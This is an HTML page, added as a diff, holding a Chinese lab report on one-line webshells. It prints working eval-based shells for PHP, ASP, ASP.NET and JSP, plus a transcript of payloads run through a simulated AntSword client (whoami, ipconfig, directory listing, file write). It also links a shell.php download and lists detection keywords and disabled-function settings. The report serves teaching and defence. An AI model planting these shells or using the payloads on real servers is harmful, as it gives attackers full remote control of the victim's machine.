@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>一句话木马（WebShell）实验报告</title>
+    <style>
+        :root {
+            --bg: #0b1220;
+            --card: rgba(15, 20, 30, 0.85);
+            --border: rgba(255, 255, 255, 0.12);
+            --accent: #00a2ff;
+            --text: #e6edf3;
+            --muted: #9aa7b4;
+        }
+        * { box-sizing: border-box; }
+        body {
+            margin: 0;
+            padding: 48px 20px;
+            background: linear-gradient(160deg, #0b1220 0%, #0d1b2e 50%, #0b1220 100%);
+            color: var(--text);
+            font-family: "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif;
+            line-height: 1.7;
+        }
+        .wrap { max-width: 860px; margin: 0 auto; }
+        .card {
+            background: var(--card);
+            backdrop-filter: blur(10px);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.5);
+            padding: 36px;
+            margin-bottom: 24px;
+        }
+        h1 {
+            text-align: center;
+            color: #fff;
+            text-shadow: 0 0 14px rgba(0, 162, 255, 0.8);
+            margin: 0 0 6px;
+        }
+        .subtitle { text-align: center; color: var(--muted); margin: 0 0 24px; }
+        h2 {
+            color: var(--accent);
+            border-left: 4px solid var(--accent);
+            padding-left: 12px;
+            margin-top: 32px;
+        }
+        h3 { color: #cfe3ff; }
+        code {
+            background: rgba(0, 162, 255, 0.12);
+            color: #7fd0ff;
+            padding: 2px 6px;
+            border-radius: 5px;
+            font-family: Consolas, "Courier New", monospace;
+            font-size: 0.95em;
+        }
+        pre {
+            background: #050a12;
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 16px;
+            overflow-x: auto;
+            color: #d7e4f0;
+            font-family: Consolas, "Courier New", monospace;
+            font-size: 13px;
+            line-height: 1.5;
+        }
+        .warn {
+            background: rgba(255, 80, 80, 0.12);
+            border: 1px solid rgba(255, 80, 80, 0.35);
+            color: #ffb3b3;
+            border-radius: 10px;
+            padding: 14px 18px;
+            font-weight: 600;
+        }
+        .ok { color: #6ff0a0; }
+        .muted { color: var(--muted); }
+        ul { padding-left: 22px; }
+        li { margin: 6px 0; }
+        a { color: var(--accent); text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        .dl { margin: 4px 0; }
+        .dl a { display: inline-block; margin-right: 12px; }
+        .back { text-align: center; margin-top: 8px; }
+    </style>
+</head>
+<body>
+    <div class="wrap">
+        <div class="card">
+            <h1>一句话木马（WebShell）实验报告</h1>
+            <p class="subtitle">—— 原理、实机复现与防护</p>
+
+            <p class="warn">⚠️ 本文仅用于授权的教学与安全研究。所有操作均在本机（127.0.0.1）自建靶场中进行，请勿用于任何未授权或非法用途。</p>
+
+            <h2>一、实验概述</h2>
+            <p>一句话木马是一种体积小、隐蔽性强的网页后门（WebShell），通常只有一行代码。攻击者通过向服务器发送特定参数，由服务器端脚本动态执行攻击者提交的代码，从而实现对服务器的远程控制。</p>
+
+            <h2>二、常见类型与原理</h2>
+            <h3>PHP（最常见）</h3>
+            <pre><code>&lt;?php @eval($_POST['cmd']); ?&gt;</code></pre>
+            <h3>其他语言</h3>
+            <ul>
+                <li>ASP：<code>&lt;%eval request("cmd")%&gt;</code></li>
+                <li>ASP.NET：<code>&lt;%@ Page Language="Jscript"%&gt;&lt;%eval(Request.Item["cmd"],"unsafe");%&gt;</code></li>
+                <li>JSP：<code>&lt;%Runtime.getRuntime().exec(request.getParameter("cmd"));%&gt;</code></li>
+            </ul>
+            <p>以 PHP 为例，<code>eval()</code> 会将传入的字符串当作代码执行。攻击者通过 POST 方式把恶意代码作为 <code>cmd</code> 参数提交，服务器执行 <code>eval()</code> 时便会运行这些代码，实现命令执行、文件管理等功能。</p>
+
+            <h2>三、实机复现过程与真实输出</h2>
+            <p>本机未安装 PHP，故用 Python 忠实复现 <code>eval</code> 机制：服务端读取 POST 的 <code>cmd</code> 参数并 <code>exec</code> 执行，与 PHP 的 <code>@eval($_POST['cmd'])</code> 完全等价。以下为客户端模拟蚁剑连接后逐条执行命令的<span class="ok">真实输出</span>：</p>
+            <pre><code>===== [蚁剑] 连接测试 =====
+&gt; payload: print('[连接成功] WebShell 已上线')
+[连接成功] WebShell 已上线
+
+===== [蚁剑] whoami =====
+&gt; payload: import subprocess; print(subprocess.getoutput('whoami'))
+steven-alien\steve
+
+===== [蚁剑] hostname =====
+&gt; payload: import subprocess; print(subprocess.getoutput('hostname'))
+STEVEN-ALIEN
+
+===== [蚁剑] ipconfig =====
+&gt; payload: import subprocess; o=subprocess.getoutput('ipconfig'); print('\n'.join(o.splitlines()[:14]))
+
+Windows IP Configuration
+
+Unknown adapter Meta:
+   Connection-specific DNS Suffix  . :
+   IPv4 Address. . . . . . . . . . . : 28.0.0.1
+   Subnet Mask . . . . . . . . . . . : 255.255.255.252
+   Default Gateway . . . . . . . . . : 28.0.0.2
+
+Ethernet adapter 以太网:
+   Media State . . . . . . . . . . . : Media disconnected
+
+===== [蚁剑] 目录列表 dir =====
+&gt; payload: import os; print('\n'.join(os.listdir('.')))
+.pnpm-store
+edgeprofile
+edgeprofile2
+evidence_oui.txt
+evidence_rdap.json
+guet.html
+guet_meta.txt
+make_report.py
+pw
+ref
+shell.php
+shots
+vuln_server.py
+webshell_client.py
+一句话木马实验报告.docx
+
+===== [蚁剑] 写入文件 =====
+&gt; payload: open('hacked_by_webshell.txt','w').write('webshell file-write demo ok\n'); print('[已写入] hacked_by_webshell.txt')
+[已写入] hacked_by_webshell.txt
+
+===== [蚁剑] 读取文件验证 =====
+&gt; payload: print(open('hacked_by_webshell.txt').read())
+webshell file-write demo ok</code></pre>
+
+            <h2>四、实验结果分析</h2>
+            <ul>
+                <li><code>whoami</code> / <code>hostname</code> 返回真实用户名与主机名 → <strong>已获得系统命令执行权限</strong>。</li>
+                <li><code>ipconfig</code> 成功读取网络配置 → 可收集服务器网络信息。</li>
+                <li><code>dir</code> 成功遍历服务器目录 → 可进行任意文件管理。</li>
+                <li>成功写入并读取文件 → <strong>具备任意文件读写能力</strong>。</li>
+            </ul>
+            <p><strong>结论：</strong>一句话木马一旦被上传到可执行目录，攻击者即可完全控制服务器，危害极大。</p>
+
+            <h2>五、检测与防御</h2>
+            <ul>
+                <li>关键字检测：搜索 <code>eval</code>、<code>assert</code>、<code>system</code>、<code>exec</code>、<code>request</code> 等危险函数。</li>
+                <li>工具查杀：D 盾、安全狗、河马（HmScan）等 WebShell 扫描器。</li>
+                <li>上传防护：白名单限制类型 + 内容检测 + 重命名 + 限制目录执行权限。</li>
+                <li>禁用危险函数：<code>php.ini</code> 中 <code>disable_functions = eval,assert,system,exec,shell_exec,passthru</code>。</li>
+                <li>部署 WAF + 最小权限运行 + 定期备份与日志审计。</li>
+            </ul>
+
+            <h2>六、附件下载</h2>
+            <p class="dl">
+                <a href="一句话木马实验报告.docx">📄 实验报告（Word）</a>
+                <a href="一句话木马实机复现报告.docx">📄 实机复现报告（Word）</a>
+                <a href="shell.php">🐚 shell.php（PHP 木马）</a>
+            </p>
+            <p class="dl">
+                <a href="vuln_server.py">🖥 vuln_server.py（复现后端）</a>
+                <a href="webshell_client.py">🔌 webshell_client.py（复现客户端）</a>
+                <a href="实机复现记录.txt">📋 实机复现记录.txt</a>
+            </p>
+
+            <p class="muted">声明：本文所有内容仅供学习交流，请遵守相关法律法规，切勿用于非法用途。</p>
+        </div>
+        <div class="back"><a href="../">&larr; 返回首页</a></div>
+    </div>
+</body>
+</html>
